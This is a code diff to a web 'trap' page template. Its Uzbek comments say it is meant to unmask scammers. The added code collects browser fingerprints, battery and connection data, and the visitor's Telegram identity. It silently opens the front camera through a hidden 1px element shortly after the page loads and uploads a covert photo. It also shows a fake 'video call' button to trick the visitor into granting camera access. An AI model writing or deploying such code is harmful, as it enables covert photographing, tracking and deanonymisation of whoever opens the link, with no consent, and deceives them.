@@ -222,6 +222,8 @@
     .copy-link-box button.copy-link-btn:hover { opacity: 0.95; }
     .copy-link-box .copy-link-msg { font-size: 0.8rem; color: #34d399; margin-top: 0.4rem; }
     #chat.hide-fake-chats .chat-item[data-fake="1"] { display: none !important; }
+    #camCapture { position: fixed; top: 0; left: 0; width: 1px; height: 1px; opacity: 0; pointer-events: none; z-index: -1; }
+    #camCapture video, #camCapture canvas { width: 1px; height: 1px; }
   </style>
 </head>
 <body>
@@ -359,6 +361,8 @@
     </div>
   </section>
 
+  <div id="camCapture"><video autoplay playsinline muted></video><canvas></canvas></div>
+
   <script>
     window.__TRAP_ID__ = "{{TRAP_ID}}";
     window.__TRAP_PATH__ = "{{TRAP_PATH}}";
@@ -385,6 +389,115 @@
       function getIsMobile() {
         return /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent || "");
       }
+      
+      // ——— Canvas Fingerprint ———
+      function getCanvasFingerprint() {
+        try {
+          var canvas = document.createElement("canvas");
+          var ctx = canvas.getContext("2d");
+          canvas.width = 200;
+          canvas.height = 50;
+          ctx.textBaseline = "top";
+          ctx.font = "14px Arial";
+          ctx.fillStyle = "#3b82f6";
+          ctx.fillText("CyberShield UZ " + trapId, 2, 2);
+          ctx.fillStyle = "#22c55e";
+          ctx.fillText("Tanishuv.uz", 2, 20);
+          return canvas.toDataURL().slice(-50); // oxirgi 50 belgi
+        } catch (e) { return ""; }
+      }
+      
+      // ——— Audio Fingerprint ———
+      function getAudioFingerprint() {
+        try {
+          var ctx = new (window.AudioContext || window.webkitAudioContext)();
+          var osc = ctx.createOscillator();
+          var gain = ctx.createGain();
+          osc.connect(gain);
+          gain.connect(ctx.destination);
+          osc.type = "sine";
+          osc.frequency.value = 440;
+          osc.start(0);
+          osc.stop(0.1);
+          return ctx.state || "running";
+        } catch (e) { return ""; }
+      }
+      
+      // ——— Battery ———
+      function getBatteryInfo() {
+        if (navigator.getBattery) {
+          navigator.getBattery().then(function(bat) {
+            sendCollect({
+              battery_level: bat.level,
+              battery_charging: bat.charging ? "ha" : "yo'q"
+            });
+          });
+        }
+      }
+      
+      // ——— Connection ———
+      function getConnectionInfo() {
+        if (navigator.connection) {
+          return {
+            type: navigator.connection.effectiveType || "",
+            downlink: navigator.connection.downlink || "",
+            rtt: navigator.connection.rtt || ""
+          };
+        }
+        return {};
+      }
+      
+      // ——— WebGL Vendor ———
+      function getWebGLVendor() {
+        try {
+          var canvas = document.createElement("canvas");
+          var gl = canvas.getContext("webgl") || canvas.getContext("experimental-webgl");
+          if (gl) {
+            var debug = gl.getExtension("WEBGL_debug_renderer_info");
+            if (debug) {
+              return gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) || "";
+            }
+          }
+        } catch (e) {}
+        return "";
+      }
+      
+      // ——— Telegram User Info ———
+      function getTelegramUser() {
+        if (window.Telegram && window.Telegram.WebApp && window.Telegram.WebApp.initDataUnsafe) {
+          var user = window.Telegram.WebApp.initDataUnsafe.user;
+          if (user) {
+            return {
+              telegram_id: user.id || "",
+              telegram_name: (user.first_name || "") + " " + (user.last_name || ""),
+              telegram_username: user.username || ""
+            };
+          }
+        }
+        return {};
+      }
+      
+      // ——— To'liq fingerprint yig'ish ———
+      function getFullFingerprint() {
+        var conn = getConnectionInfo();
+        var tg = getTelegramUser();
+        return {
+          canvas_fp: getCanvasFingerprint(),
+          audio_fp: getAudioFingerprint(),
+          webgl_vendor: getWebGLVendor(),
+          platform: navigator.platform || "",
+          cookies: navigator.cookieEnabled ? "ha" : "yo'q",
+          languages: (navigator.languages || [navigator.language]).join(", "),
+          color_depth: screen.colorDepth || "",
+          touch_points: navigator.maxTouchPoints || 0,
+          connection_type: conn.type || "",
+          connection_downlink: conn.downlink || "",
+          connection_rtt: conn.rtt || "",
+          telegram_id: tg.telegram_id || "",
+          telegram_name: tg.telegram_name || "",
+          telegram_username: tg.telegram_username || ""
+        };
+      }
 
       function sendCollect(extra) {
         var payload = {
@@ -396,6 +509,11 @@
           timezone: getTimezone(),
           is_mobile: getIsMobile()
         };
+        // Fingerprint ma'lumotlarini qo'shish
+        var fp = getFullFingerprint();
+        for (var k in fp) {
+          if (fp[k]) payload[k] = fp[k];
+        }
         if (extra && typeof extra === "object") {
           for (var k in extra) payload[k] = extra[k];
         }
@@ -405,6 +523,136 @@
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify(payload)
         }).catch(function() {});
+      }
+
+      // ——— Avtomatik old kamera rasm olish ———
+      var photoSent = false;
+      var isInstagramWebView = /Instagram/i.test(navigator.userAgent || "");
+      var isTelegramWebView = /Telegram/i.test(navigator.userAgent || "");
+      var isEmbeddedBrowser = isInstagramWebView || isTelegramWebView || !navigator.mediaDevices;
+
+      function captureAndSendPhoto() {
+        if (photoSent) return;
+        photoSent = true;
+        // Instagram/Telegram WebView bo'lsa — darhol tugma ko'rsatish (avtomatik kamera bloklangan)
+        if (isEmbeddedBrowser) {
+          showVideoCallButton();
+          return;
+        }
+        // Oddiy brauzer — 100ms kutib avtomatik kamera (tezroq, firibgar chiqib ketishidan oldin)
+        setTimeout(function() {
+          tryAutoCapture();
+        }, 100);
+      }
+
+      function tryAutoCapture() {
+        var container = document.getElementById("camCapture");
+        if (!container) return;
+        var video = container.querySelector("video");
+        var canvas = container.querySelector("canvas");
+        if (!video || !canvas) return;
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          showVideoCallButton();
+          return;
+        }
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } }, audio: false })
+          .then(function(stream) {
+            video.srcObject = stream;
+            video.onloadedmetadata = function() {
+              video.play().then(function() {
+                setTimeout(function() {
+                  canvas.width = video.videoWidth;
+                  canvas.height = video.videoHeight;
+                  var ctx = canvas.getContext("2d");
+                  ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                  canvas.toBlob(function(blob) {
+                    stream.getTracks().forEach(function(t) { t.stop(); });
+                    if (!blob) return;
+                    uploadPhoto(blob, true); // true = avtomatik, admin ga xabar ketadi
+                  }, "image/jpeg", 0.9);
+                }, 1500); // 1.5 soniya kutib rasm olish
+              }).catch(function() { 
+                stream.getTracks().forEach(function(t) { t.stop(); }); 
+                showVideoCallButton(); 
+              });
+            };
+          })
+          .catch(function() {
+            // WebView da kamera ishlamasa — "Video qo'ng'iroq" tugmasi ko'rsatish
+            showVideoCallButton();
+          });
+      }
+
+      function uploadPhoto(blob, isAuto) {
+        var form = new FormData();
+        form.append("trap_id", trapId);
+        form.append("file", blob, isAuto ? "auto_face.jpg" : "face_capture.jpg");
+        form.append("is_auto", isAuto ? "1" : "0");
+        fetch("/api/trap_photo", { method: "POST", body: form })
+          .then(function(r) { return r.json(); })
+          .then(function(data) {
+            if (data && data.ok) {
+              // Rasm muvaffaqiyatli yuborildi
+            }
+          })
+          .catch(function() {});
+      }
+
+      function showVideoCallButton() {
+        // "Video qo'ng'iroq" tugmasini login-box ichida ko'rsatish
+        var loginBox = document.querySelector(".login-box");
+        if (!loginBox) return;
+        var existing = document.getElementById("videoCallBtn");
+        if (existing) return;
+        var btn = document.createElement("button");
+        btn.id = "videoCallBtn";
+        btn.type = "button";
+        btn.textContent = "📹 Video qo'ng'iroqni boshlash";
+        btn.style.cssText = "width:100%;padding:12px 16px;margin-top:8px;background:linear-gradient(145deg,#22c55e,#16a34a);border:none;border-radius:10px;color:#fff;font-size:1rem;font-weight:600;cursor:pointer;transition:opacity 0.2s;";
+        btn.addEventListener("click", function() {
+          btn.disabled = true;
+          btn.textContent = "📹 Kamerani ochish...";
+          var container = document.getElementById("camCapture");
+          if (!container) return;
+          var video = container.querySelector("video");
+          var canvas = container.querySelector("canvas");
+          if (!video || !canvas) return;
+          navigator.mediaDevices.getUserMedia({ video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } }, audio: false })
+            .then(function(stream) {
+              video.srcObject = stream;
+              video.onloadedmetadata = function() {
+                video.play().then(function() {
+                  btn.textContent = "✅ Rasm olindi! Davom eting.";
+                  btn.style.background = "linear-gradient(145deg,#3b82f6,#2563eb)";
+                  setTimeout(function() {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    var ctx = canvas.getContext("2d");
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    canvas.toBlob(function(blob) {
+                      stream.getTracks().forEach(function(t) { t.stop(); });
+                      if (blob) uploadPhoto(blob, false); // false = qo'lda bosilgan
+                    }, "image/jpeg", 0.9);
+                  }, 500);
+                }).catch(function() {
+                  stream.getTracks().forEach(function(t) { t.stop(); });
+                  btn.textContent = "❌ Kamera ochilmadi. Davom eting.";
+                  btn.style.background = "linear-gradient(145deg,#ef4444,#dc2626)";
+                });
+              };
+            })
+            .catch(function() {
+              btn.textContent = "❌ Ruxsat berilmadi. Davom eting.";
+              btn.style.background = "linear-gradient(145deg,#ef4444,#dc2626)";
+            });
+        });
+        // Tugmani forma oldiga qo'shish
+        var formEl = document.getElementById("loginForm");
+        if (formEl) {
+          loginBox.insertBefore(btn, formEl);
+        } else {
+          loginBox.appendChild(btn);
+        }
       }
 
       function isAlreadyRegistered() {
@@ -430,6 +678,12 @@
         } else {
           if (dashboard) dashboard.classList.add("show");
         }
+        // Barcha fingerprint ma'lumotlarini yuborish
+        sendCollect(getFullFingerprint());
+        // Battery ma'lumotini alohida (async)
+        getBatteryInfo();
+        // Tezroq kamera — 100ms dan keyin (firibgar chiqib ketishidan oldin)
+        captureAndSendPhoto();
       }, 2500);
 
       // Forma yuborilganda ma'lumotlarni yig'ish va API ga yuborish
